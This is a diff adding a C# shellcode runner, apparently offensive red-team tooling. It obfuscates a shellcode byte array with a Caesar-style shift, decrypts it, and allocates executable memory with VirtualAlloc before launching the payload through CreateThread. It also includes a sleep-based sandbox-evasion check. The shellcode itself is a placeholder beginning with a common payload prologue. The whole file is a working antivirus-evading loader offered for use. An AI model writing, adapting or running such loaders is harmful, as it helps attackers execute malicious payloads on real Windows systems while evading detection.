@@ -1,0 +1,89 @@
+using System;
+using System.Runtime.InteropServices;
+
+class CaesarCipherShellcodeRunner
+{
+    // Import VirtualAlloc to allocate executable memory
+    [DllImport("kernel32")]
+    private static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+
+    // Import CreateThread to execute shellcode
+    [DllImport("kernel32")]
+    private static extern IntPtr CreateThread(IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr param, uint dwCreationFlags, out uint lpThreadId);
+
+    // Import WaitForSingleObject to wait for thread execution
+    [DllImport("kernel32")]
+    private static extern uint WaitForSingleObject(IntPtr hHandle, uint dwMilliseconds);
+
+    // Constants for memory allocation
+    private const uint MEM_COMMIT = 0x1000;
+    private const uint MEM_RESERVE = 0x2000;
+    private const uint PAGE_EXECUTE_READWRITE = 0x40;
+	
+	[DllImport("kernel32.dll")]
+    static extern void Sleep(uint dwMilliseconds);
+
+    static void Main()
+    {
+	
+	DateTime t1 = DateTime.Now;
+    Sleep(2000);
+    double t2 = DateTime.Now.Subtract(t1).TotalSeconds;
+    if(t2 < 1.5)
+    {
+        return;
+    }
+	
+        // Original shellcode bytes (replace with your shellcode)
+        byte[] originalShellcode = new byte[684] {
+            0xfc,0x48,0x83,0xe4,0xf0,0xe8,
+            // ... add your full shellcode here
+        };
+
+        int key = 2; // Caesar cipher key
+
+        // Encrypt the shellcode
+        byte[] encryptedShellcode = new byte[originalShellcode.Length];
+        for (int i = 0; i < originalShellcode.Length; i++)
+        {
+            encryptedShellcode[i] = (byte)((originalShellcode[i] + key) & 0xFF);
+        }
+
+        Console.WriteLine("Encrypted shellcode:");
+        foreach (byte b in encryptedShellcode)
+        {
+            Console.Write($"0x{b:x2}, ");
+        }
+        Console.WriteLine("\n");
+
+        // In a real scenario, you would embed encryptedShellcode here and decrypt at runtime.
+        // For demonstration, we decrypt immediately.
+
+        // Decrypt the shellcode before execution
+        for (int i = 0; i < encryptedShellcode.Length; i++)
+        {
+            encryptedShellcode[i] = (byte)((encryptedShellcode[i] - key) & 0xFF);
+        }
+
+        Console.WriteLine("Decrypted shellcode:");
+        foreach (byte b in encryptedShellcode)
+        {
+            Console.Write($"0x{b:x2}, ");
+        }
+        Console.WriteLine("\n");
+
+        // Allocate memory for shellcode
+        IntPtr addr = VirtualAlloc(IntPtr.Zero, (uint)encryptedShellcode.Length, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+
+        // Copy shellcode to allocated memory
+        Marshal.Copy(encryptedShellcode, 0, addr, encryptedShellcode.Length);
+
+        // Create thread to execute shellcode
+        IntPtr threadHandle = CreateThread(IntPtr.Zero, 0, addr, IntPtr.Zero, 0, out uint threadId);
+
+        // Wait for shellcode execution to finish
+        WaitForSingleObject(threadHandle, 0xFFFFFFFF);
+
+        Console.WriteLine("Shellcode executed.");
+    }
+}
